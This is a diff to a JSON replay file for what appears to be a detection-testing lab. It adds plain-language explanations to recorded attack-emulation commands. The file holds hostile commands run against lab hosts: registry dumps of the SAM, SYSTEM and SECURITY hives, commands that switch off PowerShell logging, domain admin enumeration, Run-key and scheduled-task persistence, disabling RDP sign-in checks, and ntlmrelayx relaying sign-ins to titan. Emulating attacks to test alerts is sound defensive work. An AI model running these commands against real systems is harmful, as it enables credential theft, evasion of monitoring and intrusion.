@@ -1,5 +1,5 @@
 {
-  "_": "Finished attack runs the watch room plays back (ADR-0237), newest first. Each move says who did it to whom, which rules should have noticed and which alerts odin raised. It never says whether a move was caught: replay.js works that out from the alerts, and scripts/test_kingdom.mjs holds every alert and time to the run's record. `scripts/assert_atomics.py --save-replay` writes a run in this shape. `screen` is what the three screens under the map show: `ran`, the commands; `note`, said in place of one left out; `wire`, what fenrir recorded, with names for addresses. This file is public: no address, no password, no hash.",
+  "_": "Finished attack runs the watch room plays back (ADR-0237), newest first. Each move says who did it to whom, which rules should have noticed and which alerts odin raised. It never says whether a move was caught: replay.js works that out from the alerts, and scripts/test_kingdom.mjs holds every alert and time to the run's record. `scripts/assert_atomics.py --save-replay` writes a run in this shape. `screen` is what the three screens under the map show: `ran`, the commands, each with what it `means` in plain words; `note`, said in place of one left out; `wire`, what fenrir recorded, with names for addresses. This file is public: no address, no password, no hash.",
   "runs": [
     {
       "id": "2026-12-31-atomics",
@@ -23,9 +23,9 @@
           ],
           "screen": {
             "ran": [
-              { "on": "titan", "line": "reg save HKLM\\sam %temp%\\sam" },
-              { "on": "titan", "line": "reg save HKLM\\system %temp%\\system" },
-              { "on": "titan", "line": "reg save HKLM\\security %temp%\\security" }
+              { "on": "titan", "line": "reg save HKLM\\sam %temp%\\sam", "means": "Saves the file that holds titan's own accounts and their scrambled passwords." },
+              { "on": "titan", "line": "reg save HKLM\\system %temp%\\system", "means": "Saves the file with the key that unlocks the first one." },
+              { "on": "titan", "line": "reg save HKLM\\security %temp%\\security", "means": "Saves the file where Windows keeps its services' secrets and recent domain sign-ins." }
             ],
             "wire": []
           }
@@ -44,11 +44,11 @@
           ],
           "screen": {
             "ran": [
-              { "on": "titan", "line": "reg add HKCU\\Software\\Policies\\Microsoft\\Windows\\PowerShell\\ModuleLogging /v EnableModuleLogging /t REG_DWORD /d 0 /f" },
-              { "on": "titan", "line": "reg add HKCU\\Software\\Policies\\Microsoft\\Windows\\PowerShell\\ScriptBlockLogging /v EnableScriptBlockLogging /t REG_DWORD /d 0 /f" },
-              { "on": "titan", "line": "reg add HKCU\\Software\\Policies\\Microsoft\\Windows\\PowerShell\\Transcription /v EnableTranscripting /t REG_DWORD /d 0 /f" },
-              { "on": "titan", "line": "reg add HKCU\\Software\\Policies\\Microsoft\\Windows\\PowerShell /v EnableScripts /t REG_DWORD /d 0 /f" },
-              { "on": "titan", "line": "reg delete HKCU\\Software\\Policies\\Microsoft\\Windows\\PowerShell /v EnableScripts /f >nul 2>&1" }
+              { "on": "titan", "line": "reg add HKCU\\Software\\Policies\\Microsoft\\Windows\\PowerShell\\ModuleLogging /v EnableModuleLogging /t REG_DWORD /d 0 /f", "means": "Stops Windows noting which PowerShell commands are used." },
+              { "on": "titan", "line": "reg add HKCU\\Software\\Policies\\Microsoft\\Windows\\PowerShell\\ScriptBlockLogging /v EnableScriptBlockLogging /t REG_DWORD /d 0 /f", "means": "Stops it keeping the full text of each script that runs." },
+              { "on": "titan", "line": "reg add HKCU\\Software\\Policies\\Microsoft\\Windows\\PowerShell\\Transcription /v EnableTranscripting /t REG_DWORD /d 0 /f", "means": "Stops it saving a transcript of each PowerShell session." },
+              { "on": "titan", "line": "reg add HKCU\\Software\\Policies\\Microsoft\\Windows\\PowerShell /v EnableScripts /t REG_DWORD /d 0 /f", "means": "Changes the setting that says whether PowerShell scripts may run." },
+              { "on": "titan", "line": "reg delete HKCU\\Software\\Policies\\Microsoft\\Windows\\PowerShell /v EnableScripts /f >nul 2>&1", "means": "Removes that last setting again, and hides any message about it." }
             ],
             "wire": []
           }
@@ -67,8 +67,8 @@
           ],
           "screen": {
             "ran": [
-              { "on": "carbuncle", "line": "net user /domain" },
-              { "on": "carbuncle", "line": "net group /domain" }
+              { "on": "carbuncle", "line": "net user /domain", "means": "Asks the domain for the name of every user account." },
+              { "on": "carbuncle", "line": "net group /domain", "means": "Asks for the name of every group in the domain." }
             ],
             "wire": [
               { "at": "2026-12-31T14:38:32.878Z", "from": "carbuncle", "to": "bahamut", "what": "conn  445/tcp, smb ntlm dce_rpc" },
@@ -93,10 +93,10 @@
           ],
           "screen": {
             "ran": [
-              { "on": "carbuncle", "line": "net localgroup" },
-              { "on": "carbuncle", "line": "net group /domain" },
-              { "on": "carbuncle", "line": "net group \"enterprise admins\" /domain" },
-              { "on": "carbuncle", "line": "net group \"domain admins\" /domain" }
+              { "on": "carbuncle", "line": "net localgroup", "means": "Lists the groups on carbuncle itself." },
+              { "on": "carbuncle", "line": "net group /domain", "means": "Asks for the name of every group in the domain." },
+              { "on": "carbuncle", "line": "net group \"enterprise admins\" /domain", "means": "Asks who is in the group that controls every domain." },
+              { "on": "carbuncle", "line": "net group \"domain admins\" /domain", "means": "Asks who is in the group that controls this domain." }
             ],
             "wire": [
               { "at": "2026-12-31T14:39:16.004Z", "from": "carbuncle", "to": "bahamut", "what": "conn  445/tcp, smb ntlm dce_rpc" },
@@ -122,7 +122,7 @@
           ],
           "screen": {
             "ran": [
-              { "on": "carbuncle", "line": "net group /domain \"Domain controllers\"" }
+              { "on": "carbuncle", "line": "net group /domain \"Domain controllers\"", "means": "Asks which machines are domain controllers." }
             ],
             "wire": [
               { "at": "2026-12-31T14:39:58.457Z", "from": "carbuncle", "to": "bahamut", "what": "conn  445/tcp, smb ntlm dce_rpc" },
@@ -146,8 +146,8 @@
           ],
           "screen": {
             "ran": [
-              { "on": "carbuncle", "line": "nltest /domain_trusts" },
-              { "on": "carbuncle", "line": "nltest /trusted_domains" }
+              { "on": "carbuncle", "line": "nltest /domain_trusts", "means": "Lists the domains that this one trusts." },
+              { "on": "carbuncle", "line": "nltest /trusted_domains", "means": "Asks for the trusted domains a second way." }
             ],
             "wire": [
               { "at": "2026-12-31T14:40:34.218Z", "from": "carbuncle", "to": "leviathan", "what": "ldap_search  389/udp" },
@@ -172,7 +172,7 @@
           ],
           "screen": {
             "ran": [
-              { "on": "carbuncle", "line": "SCHTASKS /Create /SC ONCE /TN spawn /TR C:\\windows\\system32\\cmd.exe /ST 20:10" }
+              { "on": "carbuncle", "line": "SCHTASKS /Create /SC ONCE /TN spawn /TR C:\\windows\\system32\\cmd.exe /ST 20:10", "means": "Sets a task named spawn to open a command window once, at 8:10 PM." }
             ],
             "wire": []
           }
@@ -191,7 +191,7 @@
           ],
           "screen": {
             "ran": [
-              { "on": "carbuncle", "line": "REG ADD \"HKCU\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\" /V \"Atomic Red Team\" /t REG_SZ /F /D \"C:\\Path\\AtomicRedTeam.exe\"" }
+              { "on": "carbuncle", "line": "REG ADD \"HKCU\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\" /V \"Atomic Red Team\" /t REG_SZ /F /D \"C:\\Path\\AtomicRedTeam.exe\"", "means": "Adds a program to the list Windows starts when this user signs in." }
             ],
             "wire": []
           }
@@ -228,7 +228,7 @@
           ],
           "screen": {
             "ran": [
-              { "on": "bahamut", "line": "reg add \"HKEY_LOCAL_MACHINE\\SYSTEM\\CurrentControlSet\\Control\\Terminal Server\\WinStations\\RDP-Tcp\" /v UserAuthentication /d 0 /t REG_DWORD /f" }
+              { "on": "bahamut", "line": "reg add \"HKEY_LOCAL_MACHINE\\SYSTEM\\CurrentControlSet\\Control\\Terminal Server\\WinStations\\RDP-Tcp\" /v UserAuthentication /d 0 /t REG_DWORD /f", "means": "Stops remote desktop asking for a sign-in before it opens the screen." }
             ],
             "wire": []
           }
@@ -278,7 +278,7 @@
           "alerts": [],
           "screen": {
             "ran": [
-              { "on": "ragnarok", "line": "ntlmrelayx.py -t smb://titan -smb2support -i" }
+              { "on": "ragnarok", "line": "ntlmrelayx.py -t smb://titan -smb2support -i", "means": "Waits for a sign-in, passes it on to titan, and keeps that connection open to type into." }
             ],
             "wire": [
               { "at": "2026-12-29T10:30:14.084Z", "from": "ragnarok", "to": "titan", "what": "conn  445/tcp, smb ntlm dce_rpc, open 272 s" },
@@ -296,9 +296,9 @@
           "alerts": [],
           "screen": {
             "ran": [
-              { "on": "ragnarok", "line": "nc 127.0.0.1 11000" },
-              { "on": "ragnarok", "line": "shares" },
-              { "on": "ragnarok", "line": "use Finance" }
+              { "on": "ragnarok", "line": "nc 127.0.0.1 11000", "means": "Steps into the connection that was kept open." },
+              { "on": "ragnarok", "line": "shares", "means": "Lists titan's shared folders." },
+              { "on": "ragnarok", "line": "use Finance", "means": "Opens the one named Finance." }
             ],
             "wire": [
               { "at": "2026-12-29T10:31:49.050Z", "from": "ragnarok", "to": "titan", "what": "smb_mapping  \\\\titan\\IPC$" },
@@ -318,7 +318,7 @@
           "alerts": [],
           "screen": {
             "ran": [
-              { "on": "bahamut", "line": "net use \\\\ragnarok\\IPC$" }
+              { "on": "bahamut", "line": "net use \\\\ragnarok\\IPC$", "means": "Makes bahamut connect to ragnarok, signing in as the administrator." }
             ],
             "wire": [
               { "at": "2026-12-29T11:26:44.899Z", "from": "bahamut", "to": "ragnarok", "what": "conn  445/tcp, smb ntlm" },
@@ -338,7 +338,7 @@
           "witness": { "who": "fenrir", "saw": "the administrator's sign-in coming from ragnarok" },
           "screen": {
             "ran": [
-              { "on": "ragnarok", "line": "ntlmrelayx.py -t smb://titan -smb2support" }
+              { "on": "ragnarok", "line": "ntlmrelayx.py -t smb://titan -smb2support", "means": "Waits for the next sign-in and passes it on to titan. Given no other order, it copies the password store." }
             ],
             "wire": [
               { "at": "2026-12-29T11:26:44.903Z", "from": "ragnarok", "to": "titan", "what": "conn  445/tcp, smb ntlm dce_rpc, open 147 s" },
